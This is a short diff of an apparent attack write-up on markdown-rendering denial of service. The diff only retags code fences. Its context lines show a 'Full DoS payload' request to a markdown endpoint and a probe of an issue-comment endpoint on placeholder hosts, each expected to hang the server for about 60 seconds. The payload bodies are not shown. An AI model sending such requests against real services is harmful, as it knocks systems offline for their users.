@@ -71,7 +71,7 @@ curl -X POST https://target.example.com/markdown \
 
 **Full DoS payload:**
 
-```
+```http
 POST /markdown HTTP/1.1
 Host: api.target.example.com
 Content-Type: application/json
@@ -82,7 +82,7 @@ Content-Type: application/json
 }
 ```
 
-```
+```text
 # Expected: hangs ~60 seconds, then 502/504 or connection timeout
 ```
 
@@ -137,7 +137,7 @@ grep -ri "cmark\|markdown" requirements.txt setup.cfg pyproject.toml
 
 **Probe issue tracker comment endpoint:**
 
-```
+```http
 POST /api/v4/projects/1/issues/1/notes HTTP/1.1
 Host: target.example.com
 Content-Type: application/json
@@ -148,7 +148,7 @@ Authorization: Bearer <token>
 }
 ```
 
-```
+```text
 # Server renders markdown server-side before storing → request hangs ~60 seconds
 ```
 
